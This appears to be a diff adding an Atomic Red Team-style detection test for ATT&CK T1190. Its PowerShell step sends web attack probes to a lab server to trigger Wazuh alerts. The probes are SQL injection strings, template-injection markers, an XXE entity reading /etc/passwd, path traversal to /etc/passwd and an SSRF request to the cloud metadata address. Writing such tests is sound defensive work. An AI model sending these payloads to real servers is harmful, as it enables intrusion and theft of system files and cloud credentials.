@@ -1,0 +1,42 @@
+attack_technique: T1190
+display_name: Exploit Public-Facing Application
+atomic_tests:
+- name: ARTEX - Injection probe strings (SQLi, SSTI, XXE, path traversal)
+  auto_generated_guid: b2bff1c9-3cd1-4f34-b80b-370d33f4f3ec
+  description: |
+    Emulates the exploitation probes the FBI and CrowdStrike list for ARTEX
+    agents (SQL injection, SSTI, XXE, path traversal). Only the request strings
+    are sent, to a lab page that does not process them; the goal is the access
+    log line, not exploitation.
+    Expected Wazuh telemetry: Apache lines with the probe in url; stock rules
+    31103/31152 (SQL injection) and 31104/31153 (common web attack), plus ARTEX
+    rules for SSTI and XXE markers.
+  supported_platforms:
+  - windows
+  - linux
+  input_arguments:
+    target_url:
+      description: Base URL of the lab web server (no trailing slash)
+      type: string
+      default: http://192.0.2.10
+    user_agent:
+      description: User agent sent with every request
+      type: string
+      default: python-requests/2.31.0
+    delay_ms:
+      description: Pause between requests in milliseconds
+      type: integer
+      default: 500
+  executor:
+    name: powershell
+    elevation_required: false
+    command: |
+      $c = if ($IsLinux -or $IsMacOS) { 'curl' } else { 'curl.exe' }
+      $out = [System.IO.Path]::GetTempPath() + 'artex-lab.out'
+      $probes = "/index.php?id=1%20union%20select%201,2,3", "/index.php?id=1'%20or%20'1'='1", "/search.php?q=%7B%7B7*7%7D%7D", "/render.php?tpl=%24%7B7*7%7D", "/xml.php?data=%3C!DOCTYPE%20x%20%5B%3C!ENTITY%20e%20SYSTEM%20%22file:///etc/passwd%22%3E%5D%3E", "/download.php?file=../../../../etc/passwd", "/fetch.php?url=http://169.254.169.254/latest/meta-data/"
+      foreach ($p in $probes) {
+        & $c -s -o $out -w "%{http_code} $p`n" -A "#{user_agent}" "#{target_url}$p"
+        Start-Sleep -Milliseconds #{delay_ms}
+      }
+    cleanup_command: |
+      Remove-Item ([System.IO.Path]::GetTempPath() + 'artex-lab.out') -ErrorAction Ignore
